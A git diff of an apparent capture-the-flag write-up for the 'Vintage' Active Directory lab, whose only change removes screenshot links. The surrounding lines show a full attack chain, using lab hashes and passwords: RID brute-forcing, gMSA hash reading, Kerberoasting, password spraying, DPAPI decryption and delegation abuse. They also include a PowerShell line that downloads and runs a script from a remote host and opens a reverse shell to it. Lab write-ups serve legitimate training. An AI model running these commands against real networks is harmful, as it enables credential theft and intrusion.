@@ -77,7 +77,6 @@ Read access to the IPC$ share lets us brute force RIDs to enumerate domain users
 nxc smb 10.129.231.205 -u p.rosa -p Rosaisbest123 -k --rid-brute | awk '/SidTypeUser/ {split($6,a,"\\"); print a[2]}' > users.txt
 ```
 
-![RID brute output](/assets/writeups/vintage/img-001-003.png)
 
 Remove the Administrator and computer accounts from the list, then review what's left:
 
@@ -127,7 +126,6 @@ nxc smb 10.129.231.205 -u 'FS01$' -p fs01 -k
 SMB  10.129.231.205  445  dc01  [+] vintage.htb\FS01$:fs01
 ```
 
-![nxc successful auth for FS01$](/assets/writeups/vintage/img-002-006.png)
 
 **Result:** Valid credentials for `FS01$`.
 
@@ -137,7 +135,6 @@ SMB  10.129.231.205  445  dc01  [+] vintage.htb\FS01$:fs01
 
 BloodHound shows that `DOMAIN COMPUTERS` has `ReadGMSAPassword` over `GMSA01$`. That lets us read the gMSA's password (NT hash).
 
-![BloodHound graph showing ReadGMSAPassword and GenericWrite edges](/assets/writeups/vintage/img-003-007.png)
 
 **Result:** NT hash for `gMSA01$`:
 
@@ -162,7 +159,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u 'gmsa0
 [+] gmsa01$ added to ServiceManagers
 ```
 
-![bloodyAD group add output](/assets/writeups/vintage/img-003-008.png)
 
 Group membership only takes effect in a new ticket, so we request a fresh TGT:
 
@@ -171,7 +167,6 @@ nxc smb 10.129.231.205 -u 'gmsa01$' -H c2a62f7969f0355adac95b40dda45d13 -k --gen
 export KRB5CCNAME=/tmp/gmsa01.ccache2.ccache
 ```
 
-![New TGT generation output](/assets/writeups/vintage/img-003-009.png)
 
 **Result:** New TGT for `gmsa01$` that includes the `ServiceManagers` membership.
 
@@ -209,7 +204,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u 'gmsa0
 nxc ldap 10.129.231.205 -u 'gmsa01$' -H c2a62f7969f0355adac95b40dda45d13 -k --kerberoasting krb.txt
 ```
 
-![bloodyAD UAC and SPN changes, plus the Kerberoast hash](/assets/writeups/vintage/img-004-011.png)
 
 **Result:** A `$krb5tgs$23$*svc_sql$VINTAGE.HTB$...` hash saved to `krb.txt`.
 
@@ -237,7 +231,6 @@ SMB  10.129.231.205  445  dc01  [+] vintage.htb\C.Neri:Zer0the0ne
 SMB  10.129.231.205  445  dc01  [+] vintage.htb\svc_sql:Zer0the0ne
 ```
 
-![Password spray results](/assets/writeups/vintage/img-004-012.png)
 
 `C.Neri` is a member of **Remote Management Users**, so WinRM access is possible.
 
@@ -315,7 +308,6 @@ From the Evil-WinRM session:
 iex (new-object net.webclient).DownloadString('http://10.10.14.148/Invoke-RunasCs.ps1'); Invoke-RunasCs -LogonType 9 -Username "C.Neri" -Password "Zer0the0ne" -Domain vintage.htb -Command powershell.exe -Remote 10.10.14.148:9001 -ForceProfile
 ```
 
-![Invoke-RunasCs launched from Evil-WinRM, and the listener receiving the shell](/assets/writeups/vintage/img-008-016.png)
 
 **Result:** Fully interactive PowerShell as `C.Neri` on the listener.
 
@@ -372,7 +364,6 @@ echo '<base64 of 99cf4a1a-a552-4cf7-a8d7-aca2d6f7339b>' | base64 -d > 99cf4a1a-a
 echo '<base64 of 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847>' | base64 -d > 4dbf04d8-529b-4b4c-b4ae-8e875e4fe847
 ```
 
-![Decoding the files on Kali](/assets/writeups/vintage/img-009-019.png)
 
 ### Decrypting the Master Key
 
@@ -435,7 +426,6 @@ bloodyAD --host dc01.vintage.htb --dc-ip 10.129.231.205 -d vintage.htb -u c.neri
 entryAlreadyExists ... The specified account name is already a member of the group.
 ```
 
-![bloodyAD error showing existing membership](/assets/writeups/vintage/img-011-025.png)
 
 So we add the computer account `FS01$` instead:
 
@@ -473,7 +463,6 @@ export KRB5CCNAME=Administrator@HTTP_dc01.vintage.htb@VINTAGE.HTB.ccache
 
 Passing this ticket didn't work, so impersonate another privileged account.
 
-![FS01$ added to DelegatedAdmins, kinit/klist, and getST for Administrator](/assets/writeups/vintage/img-011-026.png)
 
 ### Impersonating L.Bianchi_adm
 
